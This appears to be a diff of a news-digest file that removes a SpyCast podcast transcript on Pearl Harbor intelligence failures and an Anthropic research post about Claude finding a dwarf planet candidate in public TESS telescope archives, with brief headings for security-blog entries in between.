-Well, it was very interesting. This War on the Rocks article that said very blatantly that white Christian male homogeneous groupthink was responsible for the debacle at Pearl Harbor. And I took umbrage with it because I had written a book on military intelligence in the Pacific, and my focus was on the Central Pacific Drive. It wasn’t on Pearl Harbor, but I’d researched what America was doing intelligence-wise before, during, and right after Pearl Harbor. And I knew that there had been several gentlemen that had made possible prognostications that the Japanese might very well hit us at Pearl Harbor and we needed to be prepared for it. So I spent about six months researching through the congressional record and some books that talked about the war from the Japanese angle. And I came up with this article and I submitted it to several different publications, including the American Intelligence Journal. They accepted the article immediately and published it. I think it was about a year or two later.
-
-Mark Jacobson:
-
-So this year is not just the 85th anniversary of the attack on Pearl Harbor, but also the 25th anniversary of the attacks of 9/11, two of many systemic or catastrophic intelligence failures when we look back at history. What do you think makes events like this resonate even decades later?
-
-Jeff Moore:
-
-It is the tremendous amount of damage done coupled with the outlandish or audacious surprise that come with these kind of attacks.
-
-Mark Jacobson:
-
-Now, of course, on Monday, December 8th, 1941, Americans woke up to not just the news, which they had received the day before, but to the headlines about the attacks. What did Americans understand about the attack on Pearl Harbor that Monday morning?
-
-Jeff Moore:
-
-Rage, that it was a surprise, I think, to the American public and that so many US sailors, around 2,000, had been killed, and a lot of them were caught in the battleships and drowned. And I think that they were completely caught by surprise. No one had declared war on us and we hadn’t declared war on anybody else. And I think the American public writ large was just blown away at how surprising and audacious it was.
-
-Mark Jacobson:
-
-Yeah, it was certainly traumatic for the American people as well, and their understanding, of course, limited to what’s in the newspapers. But what did American leaders understand about the surprise attack? In the weeks after Pearl Harbor, were they thinking about any sort of intelligence failures? Were they trying to reevaluate what they had known at the time? I mean, I’m thinking from the code breakers all the way up to the White House.
-
-Jeff Moore:
-
-Well, the nitty-gritty exploration and investigation into what happened at Pearl Harbor really didn’t get flushed out until the end of the war where Congress did their very in-depth investigations from 1945 to 1946. I think the immediate pushback was we’ve got to set up defenses so the Japanese don’t hit us again, Imperial Japan, that is. And then we’ve got to start getting our butts in gear, to put it bluntly, to start formulating a military response to go out and push out in the Pacific, find out where the Japanese naval forces are, establish lines of communications with Australia and get this war on the road.
-
-Mark Jacobson:
-
-Now, six months after Pearl Harbor, the Americans have an incredible intelligence breakthrough in terms of understanding where the Japanese are going to attack, in this case at Midway Island, understanding the Aleutians were going to be a diversion. Was there something specific after the Pearl Harbor attacks that drove American Naval Intelligence in particular to enable them to have such a great success so soon after the attack, or had that capability always been there?
-
-Jeff Moore:
-
-No, the capability hadn’t been there. So the US government, through communications intelligence, was reading diplomatic codes, but they had not cracked the Japanese naval code. And what the US Navy communications intelligence folks could do is they could interpret a radio transmission. So the Japanese were on a ship out there in the Pacific and they talked to another ship using radio. Well, the communications intelligence people at Pearl and at Cavite in the Philippines could detect that these signals were going off. They couldn’t tell what the Japanese were saying to each other ship to ship, but they could pinpoint the location of that ship and they could roughly estimate what the enemy was doing and roughly estimate where they were going.
-
-So that was what was going on before Pearl. But between Pearl and Midway, they did get to figure out roughly where the Japanese were going to assemble for Midway. They cracked that Japanese code.
-
-Mark Jacobson:
-
-Going back to the diplomatic code, so this is what the focus is prior to Pearl Harbor. There are people out there though in the naval intelligence community who do think there’s a likelihood of not just a Japanese attack in Southeast Asia, but that Pearl Harbor might be a target. We can’t call it a failure of imagination, correct?
-
-Jeff Moore:
-
-No, you can’t call it a failure of imagination, at least not on behalf of several higher-up individuals in the chain of command. For Admiral Kimmel, who was in charge of the Pacific fleet at the time, I think we can say that he had a failure of imagination, or at least that’s one of my conclusions. But there were the Department of War and eight other individuals that I discovered who had a difference of opinion and they thought that the Japanese maybe could pull off a Pearl Harbor attack or that they probably could and that we needed to be prepared for it.
-
-And that didn’t necessarily come exclusively from the breaking of the diplomatic codes. A lot of that came from just these individuals, their interpretations of Japanese capabilities, their naval capabilities, which were superior to anything we had in the Pacific at the time, and their intentions. Why wouldn’t they hit Pearl if they’re trying to take over different parts of the Pacific? The Japanese had gone into what we know as North and South Korea, I think it was in 1910, and then they went into Manchuria, what? In the late ‘20s or early ‘30s, and then went into China. And we were reading a lot of their diplomatic codes and they were saying that they were on this big broad mission in Asia of conquest. In order to keep doing that, the big bad enemy for the Japanese was the American fleet, and so why wouldn’t they hit Pearl?
-
-Mark Jacobson:
-
-In addition to an understanding by the American diplomatic and military community that Japan was on an expansionist track, did senior leaders such as Admiral Husband Kimmel understand that Pearl Harbor might be a target for the Imperial Japanese Navy?
-
-Jeff Moore:
-
-A lot of people did. Stark did, for example. Turner kind of did. There were a lot of-
-
-Mark Jacobson:
-
-The CNO at the time
-
-Jeff Moore:
-
-Yeah, right, right. So what Kimmel thought was, yeah, it’s possible that they would target Pearl Harbor, but Kimmel was an expert in the technicalities of running a Navy from a big broad perspective, but also individual ships. So Kimmel’s calculus was no one has ever taken a modern fleet like this 3,000 miles across an ocean and not been detected. So the supposition that the Japanese might try this is highly improbable. That would be number one. Number two, he knew that the Japanese carriers were short range vessels and they had to travel with a lot of fleet oilers to replenish basically the Japanese carrier’s gas tanks. It would add a lot of girth to this fleet that might cross the Pacific. And then crossing the Pacific in the middle or the warmer waters of the south, they’re going to get spotted.
-
-So the obvious route that the Japanese would take, and they did take the route, was what everybody called the northern route. Northern Pacific, icy cold, heavy, heavy seas, heavy winds, very dangerous to try to do that and refuel at the same time. And they would also have to store barrels of fuel on the decks of their ships. And again, maintain radio silence the whole time, not get seen by anybody. No one had ever tried anything remotely similar to that. That was the bulk of Kimmel’s thinking.
-
-Mark Jacobson:
-
-Am I wrong in thinking that Kimmel’s doing a little bit of mirror imaging since we, the United States, wouldn’t act in that way or assume that degree of risk? There’s no way Admiral Yamamoto and Nagumo would do the same thing.
-
-Jeff Moore:
-
-I think that’s accurate. And this is where Kimmel fell really short. So the Japanese watched what the British did at Taranto.
-
-Mark Jacobson:
-
-And for our listeners, let’s go into a little bit about what the British do at Taranto.
-
-Jeff Moore:
-
-Sure. So the British were engaged in obviously World War II before we were, and the Italians were part of the Axis, part of the German alliance, the Nazi alliance that is. So there’s this Italian fleet sitting there at Taranto Harbor and the British wanted to attack it and do severe damage to it. Well, how do you do that? Well, they’ve got these biplanes, and at the time that was the bulk of their air power coming off of the aircraft carriers were biplanes. And they’ve got these torpedoes and the way they would traditionally attack a harbor or a vessel at sea with a torpedo plane was to fly toward the ship and drop that torpedo. Now, that torpedo is going to hit the water at a steep angle, almost perpendicular. So that killer fish, that torpedo is going to go down to a depth of 60, 70 feet.
-
-Mark Jacobson:
-
-If you have a shallow harbor, you’ve got a problem.
-
-Jeff Moore:
-
-Exactly. You got a shallow harbor, that torpedo ain’t going to work. That dog don’t hunt, right? So what did the British do? They came up with this funky little contraption where they attached a cable to the torpedo and they got level with the water. They let go of the torpedo. That cable yanked that torpedo from an angle that would be straight down into the water to an angle that was parallel to the water. So basically you’ve got this killer torpedo fish and it’s doing a belly flop into the water. So it didn’t dive deep, it stayed shallow. They turned their deep water torpedoes into shallow water killers, and it worked like greased rails. The Japanese saw this happen and they thought, “Hm. If we’re going to attack Pearl Harbor, we need to do something similar because our torpedoes are also deep water killers. We need to turn them into shallow water killers.” So they put wooden fins on their torpedoes so when they dropped them, they did not hit the water at a steep angle. They hit it like a belly buster and it worked again like greased rails.
-
-Mark Jacobson:
-
-Now, in terms of Kimmel’s view on what the Japanese capabilities were, were there differences in terms of what his intelligence analysts were telling him? Did they have different views on Japanese operational approaches or their willingness to take risk that might’ve indicated that Pearl Harbor was indeed not just a likely target, but a very viable target for Japanese military assets?
-
-Jeff Moore:
-
-My understanding throughout my research and for the book that I wrote, Spies for Nimitz, was that there was not a lot of deep analysis going on regarding capabilities at the time. So you had a guy like Kimmel and he would study the Japanese fleet and he recognized that it was technologically superior to the US fleet in every way. And everybody up and down the chain of command said the same thing. The interpretation part, what might the Japanese do with their combat power came from radio intelligence. And there was one group of people at Station HYPO, radio intelligence, communications intelligence, that had lost the Japanese fleet. They didn’t know where it was. The other thing that happened was the radio communications folks in the Philippines at Cavite said, “We’re getting indications that the Japanese fleet is coming towards Southeast Asia.” So Kimmel was at a loss. He didn’t really know what was going on.
-
-And then on top of that, the Japanese carried out this denial and deception operation where they maintain fake radio traffic around Tokyo Bay to make it seem like the Japanese fleet was still there. And that was the intelligence that Kimmel said he had to go on at the time. But regarding the technology, going back to the torpedo thing, there was no indication whatsoever that he looked at Taranto and said, “Hey, the Japanese might try that over here.” But Secretary of Navy William Knox did, and he said so in a communique to Kimmel and the rest of the higher ups in the chain of command, but it was kind of blown off by Kimmel.
-
-Mark Jacobson:
-
-Do you think Kimmel was a bit narrow-minded when it came to understanding of the Japanese adversary?
-
-Jeff Moore:
-
-I think so. He seemed to have a degree of understanding of the penchant for the Japanese surprise attack, which a lot of people up and down the chain of command did. I think that Kimmel just didn’t apply enough creativity, which was a 9/11 criticism, right? Congressional hearings on 9/11, the intelligence community in the United States just wasn’t creative enough to think, “Hey, these guys could do this.” And I think Kimmel suffered from that tremendously. He was, again, kind of a engineering technocrat when it came to what Navy ships and what a combined fleet could do. But if it seemed a little less possible or really audacious, he didn’t think that the Japanese could do that.
-
-Mark Jacobson:
-
-Let’s expand on that a little bit.
-
-Jeff Moore:
-
-Sure.
-
-Mark Jacobson:
-
-You’ve described a very dynamic operational concept from the Japanese, a sophisticated denial and deception program, a penchant for understanding technological limitations and then overcoming them. But there were also a number of analysts in the United States and leaders who simply, it appears, couldn’t get over their inability to understand Japanese technological or military prowess. And some of that, in fact, is probably due to racism. How did that affect the ability of the analysts to make sense of what they were seeing?
-
-Jeff Moore:
-
-Well, the article that I took umbrage with did make a series of compelling points about racism on both sides of the Pacific. Of course, the article concentrated on the American side, not the Japanese side. But prejudices and racism and casting negatives on the ability of your opponent happened on both sides of the Pacific.
-
-The article did a really good job of talking about, there was a group, for example, that did war games for the government. They had some outlandish assertions about the Japanese, like not being able to see very well at night. So I think it did have overall a broad impact on a lot of Americans in the military ability to see the Japanese as certainly an impending threat.
-
-But these eight officials that I found through the congressional hearings not only thought that the Japanese could do it, they came up with remedies for defenses at Pearl Harbor. So it’s been difficult for me to just narrow this down to pure prejudice and racist. It did have an impact, but I don’t think it had the impact that the authors of this particular article said that it had.
-
-Mark Jacobson:
-
-Jeff, do you think sometimes we focus so much on the American intelligence failures at Pearl Harbor, we fail to look sufficiently at how effective the Japanese were in terms of their planning? Let’s give the offense a little bit of credit first.
-
-Jeff Moore:
-
-Yeah, I think so. I think that the Americans didn’t understand some of the core abilities and the personality of Yamamoto. He was a gambler and there was not a lot of information on his personality. And carrying out an operation like this fit with his personality and his perception of warfare. And in order to move the Japanese fleet 3,000 miles through this northern route that was perilous with zero breaks in radio discipline, communications discipline, you had to be some badass officers and some badass sailors to do that. And their skillsets as pilots, they had some of the best planes in the world, some of the best pilots in the world. And the Americans definitely didn’t understand the capabilities of the Japanese zero aircraft at the time. They didn’t think that obviously the Japanese were capable of breaking through this torpedo issue, but they did. And while they deserve a lot of credit, not just for the audacity, but the technical skills in their N3 planning shop and then the ability to carry it out, it’s just astounding what they did.
-
-Mark Jacobson:
-
-Jeff, you spoke earlier about the congressional investigations. It’s not really until 1944, 1945 in the congressional hearings and the release of those materials that we begin as America to have an understanding of what took place at Pearl Harbor. Run us through what were the broad conclusions of the congressional investigation. And of course, we’re going to hit another anniversary in 2027, the National Security Act of 1947, which of course is arguably a result of the conclusions of those hearings.
-
-Jeff Moore:
-
-Certainly was. I would say that there were so many people, and these eight individuals that I identified in the War Department that put up these warnings that were real about the Japanese capabilities and possibly hitting us at Pearl, and we better batten down the hatches and do something about it. None of that was funneled through a system where there was accountability or checks and balances. In other words, saying, “Hey, Admiral Kimmel, you’re commander of the fleet out here. We see some threat information bubbling up here. We want you to do something about it.” And there was no system to make sure that Kimmel “did something about it.” So when we had the 1947 National Security Act and America put a whole lot more checks and balances and assurances and accountability that if somebody raised a threat issue, a genuine threat issue, somebody was going to do something about it. So that was one of the lessons from Pearl.
-
-Mark Jacobson:
-
-When we come back, we look at historians Roberta Wohlstetter and Gordon W. Prange and their analysis, and of course, the infamous conspiracy theory that Roosevelt sacrificed Pearl Harbor all for a ticket into the war.
-
-In the years after Pearl Harbor, we famously have Roberta Wohlstetter in the 1960s and then Gordon Prange in the 1980s, who really have done the comprehensive studies of not just the attack on Pearl Harbor, but also giving credit to Yamamoto and also assessing the intelligence failures themselves. Let’s talk about Wohlstetter a bit. What does she add to our understanding of the intelligence failures at Pearl Harbor?
-
-Jeff Moore:
-
-Signal to noise was one of her big things at which she wanted to talk about, and she did it very well. But there was so much information out there in this threat environment that it was really hard for the US intelligence community, which was fledgling at the time, it wasn’t developed like we have now, to try to figure out what’s the difference between the signal and the noise ratio. That was very difficult to do, and she did a wonderful job on that. And I would go back to the example of the communications intelligence from Cavite in the Philippines versus Station HYPO in Hawaii. They both said two different things. And Kimmel at one point turned to Station HYPO and he said, “You mean you don’t know where these carriers are? You don’t know where their Japanese fleet is? What am I supposed to do with that?” And he was right. So Wohlstetter did a wonderful job at that. Prange, on the other hand, did an amazing job of deconstructing exactly what the Japanese were doing in the buildup to Pearl Harbor and then what the Americans were doing getting ready to get hit at Pearl Harbor. And it’s one of the most fascinating books I’ve ever read.
-
-Mark Jacobson:
-
-What would you say for our viewers and listeners is the most important thing that they can get out of Gordon Prange’s analysis of what happened at Pearl Harbor?
-
-Jeff Moore:
-
-Never underestimate your opponent. Prange does an amazing job of demonstrating exactly how efficient and how much prowess the Japanese had in this sector. But he also did an interesting thing in that he brought up a lot of Japanese top officers who agreed not face-to-face with Kimmel, but they were raising the same kinds of arguments. This is madness. We’ll never be able to pull this off. And it was the technical prowess of the planners like Genda and Fuchida and Yamamoto himself that overrode that and made Pearl Harbor happen. But by and large, Prange’s book, if you’re interested in intelligence in the beginning of the Pacific War, it’s a must read.
-
-Mark Jacobson:
-
-So Wohlstetter has given us this understanding that you have this tremendous amount of intelligence information and trying to pick that signal from the noise is like the proverbial needle from the haystack. Prange reminds us that you have to give Admiral Yamamoto some credit. And then of course, the congressional hearings have led us towards a systemic failure. There’s not enough sharing of information between the Army and the Navy. We don’t have a coordinated effort where maybe we should establish some sort of central agency to help us in terms of our analytical work and the dissemination of intelligence to the president in an organized way. So that brings us a little further forward, but you also have a host of conspiracy theories that develop out there. Break it down for us a little bit in terms of what the issues that some people feel, let’s say, zealously about that haven’t been understood well enough.
-
-Jeff Moore:
-
-Right. So the conspiracy theories. Roosevelt wanted to get into World War II so badly he was willing to sacrifice Pearl. This is what the conspiracy theories say. He was willing to let the Imperial Japanese Navy get within striking distance of Pearl and then decimate it.
-
-Mark Jacobson:
-
-So the argument is that Roosevelt knew all along we had all this intelligence.
-
-Jeff Moore:
-
-Right. Yeah. I would push back against that. Even if Roosevelt was to be so sinister as to sacrifice thousands of US servicemen at Pearl Harbor and lose potentially the entire fleet and lose this, which by December 1941 was a very well-done forward deployed base. If we didn’t have Pearl, all we got is San Diego. And from Tokyo to Pearl, it’s about 3,000 miles. And from Pearl to San Diego, it’s about 2,500 miles. So if you want to get involved in a big Pacific fight, you definitely want somebody forward-deployed and that’s Pearl. So the conspiracy theorists say that he was going to sacrifice Pearl.
-
-I take umbrage with that because even if Roosevelt was sinister, he still could have set up some Navy picket lines forward. They could have served as trip wires to detect the Japanese fleet. And even if you just had a couple of cruisers or destroyers engage with the Japanese fleet and get decimated, that would’ve been enough for us to go into World War II. So I just don’t buy those conspiracy theories. He could have sacrificed a little bit in a sinister way and we still could have gotten into World War II instead of taking a chance and losing so many sailors and airmen and ships and POL, a wonderful anchorage of Pearl Harbor. I don’t think he would’ve taken that chance.
-
-Mark Jacobson:
-
-There’s really no historical evidence or information out there. And we’ve got David Kahn’s great books on code breaking. We’ve got all sorts of studies on what we knew and when we knew it, but there’s really nothing there to indicate that Washington understood even enough to know an attack was coming at Pearl Harbor, much less the time.
-
-Jeff Moore:
-
-Agreed. The Japanese just had their stuff wired tight and they did an amazing and audacious job. It just reflects how high their skillsets were in the naval sector.
-
-Mark Jacobson:
-
-Now, of course, I’m being a bit leading here, but this gets us to a larger problem. Was there enough information, however, in December 1941 to force a more general and larger alert status that might have made General Short think that sabotage wasn’t the most likely option or for Kimmel to say, “Perhaps I need to take a little more dynamic defensive posture”?
-
-Jeff Moore:
-
-Kimmel said the one thing that would’ve changed his mind was access to the diplomatic intelligence code breaking that Washington had access to. He said if he had known that the Japanese were producing this ultimatum to present to Washington that was do this or else, he would have assumed that the Japanese were going to attack him at Pearl Harbor.
-
-Mark Jacobson:
-
-But when does Washington know about that?
-
-Jeff Moore:
-
-Washington knew about that November 1941. So we didn’t have a whole lot of time to get our act together at Pearl. I think any warning is good.
-
-Mark Jacobson:
-
-Again, we’re getting into the debate itself over policy and intelligence failures. There’s a war warning sense, but Kimmel’s argument is that wasn’t enough of a warning. I mean, very reminiscent of what, August 2001, bin Laden determined to attack US.
-
-Jeff Moore:
-
-Right. So the war warning was Admiral Turner, head of war plans, Admiral Stark, who was a chief of naval operations, Admiral Chief Royal E. Ingersoll, who was assistant chief of naval operations on 27 November 1941, issued this war warning to Kimmel and other fleet officers ordering him to take, and I’m quoting, “Appropriate defensive deployment under War Plan 46.” And War Plan 46 was the Japanese are coming to get us, prepare for war now.
-
-Mark Jacobson:
-
-Coming to get us in the Philippines and Southeast Asia or coming to get us perhaps at Pearl Harbor, San Diego, San Francisco?
-
-Jeff Moore:
-
-Either or. Yeah.
-
-Mark Jacobson:
-
-I mean, it’s really interesting what you phrased, Jeff, that different analysts can get different information and of course come up with different assessments, but even those assessments and conclusions can mean different things to different commanders in the field.
-
-Jeff Moore:
-
-They can, and it also depends on how the verbiage used. So Kimmel looked at that war warning and said, “That is not technical naval nomenclature. This is not telling me that the Japanese are on the way and I’ve got to get the ships out there in the water and meet the Japanese head-on and go to war.” He didn’t see those phrases as being technically naval accurate, so he didn’t act on them.
-
-Mark Jacobson:
-
-It reminds me of the old story about when you tell a service to secure something. Does it mean to lock the door? Does it mean to grab something-
-
-Jeff Moore:
-
-Or launch patrols.
-
-Mark Jacobson:
-
-Secure your helmets or launch... Right. There are all sorts of examples of linguistic differences between the services, I think, which again, creates an argument for a greater systemic failure rather than an individual or single cause of the intelligence and maybe we’re going to say policy failure at Pearl Harbor.
-
-Jeff Moore:
-
-I think that’s absolutely correct. Why didn’t the issuers of this war warning get on the horn with Kimmel and Short and say, “Did you get the war warning that we sent yesterday, buddy? What are you doing about that? Are we doing something about that? You’re going to do something about it, right? Brief me on your actions so I can brief the president. Thanks a lot.” Didn’t happen.
-
-Mark Jacobson:
-
-Well, let me put you on the spot here.
-
-Jeff Moore:
-
-Okay.
-
-Mark Jacobson:
-
-I mean, you’ve not just looked at Pearl Harbor. You have looked at modern conflicts. You and I in the past have discussed Afghanistan. What’s bothering me is how certain does a commander need to be before taking action? Intelligence is not going to be perfect. They’re not going to have a seeing stone that tells them the future.
-
-Jeff Moore:
-
-That’s the burden of command, isn’t it? Yeah, that’s the $64,000 question. And different commanders, obviously looking at Kimmel, for example, are going to perceive threat information differently across the board. My opinion would be that if I was in charge of a base or a particular unit, I would be ensconced as much as I could in touch with my G2 or my J2 shop. Who’s feeding me this intel? And not just say, for example, you’re at a forward base in Afghanistan and the Army G2 is telling you X, Y, Z. Is there somebody in the CIA that can help me out here as well? What’s DIA HUMINT got? There’s got to be some special forces team out there operating incognito on their own.
-
-Mark Jacobson:
-
-Wait, you’re arguing for some sort of all-source intelligence organization.
-
-Jeff Moore:
-
-Yeah, how about that?
-
-Mark Jacobson:
-
-When we talk about history providing some lessons, I mean, you’re talking about applied history here. Let’s use a study of the past to understand the problems of today.
-
-Jeff Moore:
-
-Exactly. And where intelligence drops off, because like you said, it’s not going to be perfect, that’s where the commander has to make a decision. What is going to be my defense or offense posture with the information I have at hand? Me personally, I would err on the side of being a little more aggressive because you have to do a risk analysis. Here’s what the intelligence says. What is at stake here? What’s my mission? What do I have to protect? And if the Mujaheddin or the Taliban or Al-Qaeda or the Imperial Japanese fleet, if they attack this, what is at stake? Am I resting too much here? My personality would say lean forward in the foxhole and let’s send out some patrols. Even if it’s a little vague, that’s me. Kimmel, I think he was a little cautious and he really stuck to what he knew, the engineering and mechanical aspect of naval warfare.
-
-Mark Jacobson:
-
-Kimmel and Short, of course, were excoriated for their lack of action at Pearl Harbor. There have always been efforts to exonerate both of them, and history will continue over and over again with each book to be the judge. But let’s take this a little bit and think about other intelligence failures. 9/11, the 9/11 Commission Report argues that it’s a failure of imagination. We have a serious intelligence failure a couple of years ago on October 7th where it appears the Israelis had sufficient information to act on the Hamas attacks. What universal truths, if you will, can we draw from major intelligence failures?
-
-Jeff Moore:
-
-Make sure that your intelligence organization is, to put it in very broad terms, well-watered and fed. There was a book written, God, how many years ago, talking about the very first movers and shakers in the CIA. I think it’s called The Very Best Men.
-
-Mark Jacobson:
-
-The Very Best Men, Evan Thomas, right?
-
-Jeff Moore:
-
-Yeah. An amazing book, especially if you want to understand the beginnings of the Cold War, especially in Europe. Looking back historically, we can be romantic about it, but they really did seem to be the very best men. And now our bureaucracy, our intelligence bureaucracy is so huge. I think we need to pay a lot of attention to making sure that our intelligence organizations, they don’t need to be bloated, but they need the budgets and they need the personnel and they need the training and they need the experience. You can never rest on your laurels on that.
-
-Mark Jacobson:
-
-Jeff, we are not going to solve the question of the intelligence failure at Pearl Harbor today. Someone’s going to be writing another book.
-
-Jeff Moore:
-
-Another article?
-
-Mark Jacobson:
-
-Another article. There’ll be a podcast on the 100th anniversary.
-
-Jeff Moore:
-
-Right.
-
-Mark Jacobson:
-
-But let me ask you today, here, 85 years after the attacks on Pearl Harbor, were the failures largely those of gathering intelligence, understanding intelligence, sharing intelligence, or was it a failure to act?
-
-Jeff Moore:
-
-I think it was a little bit of all of that. My main criticism of Kimmel in my article was that he relied too much on his technical understanding of the enemy and his technical understanding of naval warfare, and he didn’t really seem to understand the Japanese as much as he could, and he certainly didn’t understand the context of the threat environment. Had he had better intelligence in that regard or more clear intelligence, he might’ve acted differently, but the man himself didn’t act on the threat intelligence that other people said they would’ve acted on. So I think that would be my broad conclusion in that regard.
-
-Mark Jacobson:
-
-Jeff Moore, thank you very much for joining us on SpyCast today.
-
-Jeff Moore:
-
-Thank you for having me in. It’s been a pleasure.
-
-Mark Jacobson:
-
-Thanks for listening to this episode of SpyCast. If you liked the episode, please give us a follow on Apple, Spotify, or wherever you get your podcasts. And leave us a rating or review, it really helps. And if you have any feedback or want to hear about a particular topic, you can reach us by email at spycast@spymuseum.org. I’m your guest host, Dr. Mark Jacobson, and this show is brought to you by N2K Networks, Podville Media, and the International Spy Museum in Washington DC.
-
 ### [Five Years Later: Known Log4Shell Downloads Persist](https://www.sonatype.com/blog/five-years-later-known-log4shell-downloads-persist)
 2026-12-08 · Sonatype Blog
 Evidence: first-party · 2 sources · full text
@@ -14067,66 +14883,6 @@ Custom detectors are now generally available in Cato AI Security. If a sentence 
 
 The post Zero-shot classification: how one sentence becomes a custom detector appeared first on Cato Networks.
 
-### [A new dwarf planet, hidden in public data](https://www.anthropic.com/research/new-dwarf-planet-hidden-in-public-data)
-2026-12-08 · Anthropic Research
-Evidence: first-party · single source · full text
-
-> Astronomers have found thousands of planets around other stars, but only a few dozen bodies with a size greater than 500 kilometers have been discovered in our solar system...
-
-Astronomers have found thousands of planets around other stars, but only a few dozen bodies with a size greater than 500 kilometers have been discovered in our solar system beyond Neptune. This November, a new candidate turned up in public telescope archives. It was found in parallel by a team of scientists at MIT and by Nolan Koblischke, a PhD student in astrophysics at the University of Toronto who studies galaxies. Until recently, Koblischke had never searched for a dwarf planet.
-
-Over the past three decades, astronomers have confirmed the discovery of more than 6,000 planets, but all of them are exoplanets, orbiting other stars. While there are billions of stars to search, we only have one solar system, which has been studied for centuries. As a result, finding a sizable new body that orbits the Sun is rare.
-
-In the 19th century, finding a new planet was the highest achievement in astronomy. Neptune, still the most distant planet in our solar system, was found in 1846, when Urbain Le Verrier hypothesized that a new planet could explain a slight deviation in Uranus’s orbit and predicted where astronomers should look for it. Eighty-four years passed before the hunt for another planet produced Pluto, which turned out to be smaller than our Moon. In 2005, astronomers announced they had discovered Eris, about the same size as Pluto.2 A year later, the International Astronomical Union (IAU) created a new category to clarify what counts as a planet. They classified a dwarf planet as a body that orbits the Sun and is massive enough to be round but has not cleared the orbit of other bodies.
-
-With the largest bodies in our solar system accounted for, the quest for distant planets had become a search for dwarf planets. Here, too, the list is short. Only five are officially recognized: Ceres, Pluto, Eris, Haumea, and Makemake. Four more are widely accepted as dwarf planets but not formally recognized. Beyond these, only about 20 strong candidates exceed 600 kilometers in diameter.3 Discoveries have also slowed. At least 18 very bright objects were found beyond Neptune in the 2000s, eight in the 2010s, and one between 2020 and 2025.4
-
-Part of the reason that these discoveries have ebbed might have to do with where astronomers have been looking. Some parts of the sky are much harder to search than others. These types of bodies can be detected as they can be seen moving with respect to distant stars. That’s hardest to see along the Milky Way, where crowded stars hide faint objects, so large searches have typically concentrated on emptier parts of sky.5 Fortunately, other telescopes still photographed that bright band in the Milky Way for more than a decade and made the images public.6 By directing Claude at this data, I recently found a bright new dwarf planet candidate.
-
-Two searches in parallel
-
-In October, the Vera C. Rubin Observatory announced the discovery of the brightest object beyond Neptune in more than 10 years.7 A team at MIT led by Te Han then found it in older images from TESS, a small NASA space telescope built to find exoplanets (Han et al., 2026a). The object was too faint to see in any single image, so they used a technique called shift and stack, in which images are compiled to get a clearer picture. TESS takes more than a thousand images of each patch of sky over 27 days. Because each of these images contains a little of the object’s light along with random noise from the detector and the sky, adding the images together would simply streak light across many pixels. So, before adding the images together, astronomers shift each image to follow the object’s motion, so its light falls on the same pixels every time. Stars don’t move, so they’re subtracted before stacking. For an unconfirmed object, its speed and direction are unknown, so a search has to try many possible paths.
-
-Unbeknownst to me, that team at MIT was investigating whether the same method could find objects nobody knew about—a question I was also exploring.
-
-When Claude Fable 5.2 came out in early November, I did what I usually do with a new model and gave it several challenging problems in astrophysics. One was to look for Planet 9, a full-size planet beyond Neptune that has been proposed but never observed:
-
-Please find Planet 9. Work only in your directory. Don't use more than 100 GB of storage at a time. Feel free to use the compute resources but be aware there are other people on this server. Try to find Planet 9 in public datasets. At the very least, on your journey, you could find a new candidate dwarf planet with H_V < 4.5 mag: absolute magnitude of brighter than 4.5 in the Johnson V band that can be entered into the table in https://en.wikipedia.org/wiki/List_of_possible_dwarf_planets#Brightest_unmeasured_candidates8
-
-This may sound tough, that's because it is. But you are capable of solving very tough problems, like solving nine-loops (https://www.anthropic.com/research/yes-claude-can-do-nine-loops) so take a serious crack at this.
-
-I'm inspired by stacking techniques using archival public data, e.g. see https://arxiv.org/abs/2610.40106
-
-In just under five hours, Claude found an exceptionally bright new dwarf planet candidate. It was not Planet 9, but it ranks around 20th by estimated size among known dwarf planets and candidates.
-
-How Claude searched
-
-After I gave it the initial prompt, Claude began by writing its own shift and stack software. In a field this crowded with stars, one of the trickiest steps for astronomers is subtracting out the starlight. Any starlight left behind can line up by chance when the images are stacked, mimicking a moving object. Indeed, Claude spent more effort on this than on any other part of the method, testing out several approaches on fake objects planted in real images.
-
-From there, Claude chose where to look, directing its sights at fields in the northern part of the Milky Way’s band, since that was one of the least-searched places where a dwarf planet could still be hiding. For each patch of sky, it tried up to 25,000 possible paths. Trying so many was critical to the discovery. In fact, Rice and Laughlin (2020) might have found the object in their search of the same images if only they had tried more paths.
-
-The candidate first appeared in one of those TESS fields from December 2019. One detection is not enough to go on because, invariably, trying so many paths produces convincing flukes. A real object has to be seen repeatedly in different locations as expected from gravitational motion. Claude found it again in TESS images from 2022 and 2023, then in the ground-based Zwicky Transient Facility survey. During this period of four years, the dwarf planet candidate had moved across the sky by about seven times the width of the Moon. Claude then found the object at its predicted positions in Pan-STARRS images from 2010 to 2014.
-
-Feeling fairly confident after this repeated observation, I contacted two specialists, Matt Holman and Mario Jurić, who had recently discovered a dwarf planet candidate known as 2026 ED138. Mario suggested checking archives beyond the surveys Claude had used. In an image from the Japanese Subaru telescope in Hawaii, the object sat exactly where predicted. This was the strongest evidence yet, because Claude and I had not used that image to calculate the orbit. Furthermore, Subaru confirmed the predicted position far more precisely than TESS. With Matt’s encouragement, I submitted our measurements to the Minor Planet Center, the IAU’s clearinghouse for such discoveries.
-
-From the measurements, it appears that this candidate is fairly sizable. Given its brightness and distance, we estimate that it’s 700–900 kilometers across, depending on how reflective its surface is.9 That’s about one-third the diameter of Pluto. At its farthest from the Sun, the object is nearly twice as far out as Pluto.
-
-One paper, two independent discoveries
-
-On November 16, seven days after I sent Claude my prompt, I saw that the MIT team had posted a new paper on arXiv. They had searched eight years of TESS images and found eleven new objects beyond Neptune (Han et al., 2026b). Reading down the list, I recognized that the one named TESS TNO-2 was my object!
-
-Their search was far broader than mine, and mine started from their earlier paper. But I, working with Claude, and a team at MIT had landed on the same faint point of light, each unaware of the other’s search. In fact, MIT also used AI in its work, making use of several Claude models as well as Codex for assistance with analysis code and figure generation; however, they did not have AI drive the search.
-
-When Te Han and I spoke, we realized we each had something to contribute. I had five observations from Subaru and the Isaac Newton Telescope that his team did not. To fit an orbit, we looked for the path around the Sun that best matched the observations. When we combined all of our measurements, we were able to fit an orbit with about four times the precision of his team’s original fit, particularly owing to the position measured by Subaru, which gave us more confidence in the path the object was taking. At that point, the team invited me to join their paper as a co-author.
-
-What else is in the archives?
-
-My prompt was simple enough that someone outside astronomy could have written it. And indeed, amateurs have recently used Claude and OpenAI’s models to find exoplanet candidates and a separate dwarf planet candidate roughly 600 kilometers across. An important part of what makes these searches possible is that astronomers make petabytes of data publicly accessible through archives like the Mikulski Archive for Space Telescopes, which provides the TESS images in which we discovered our dwarf planet candidate.
-
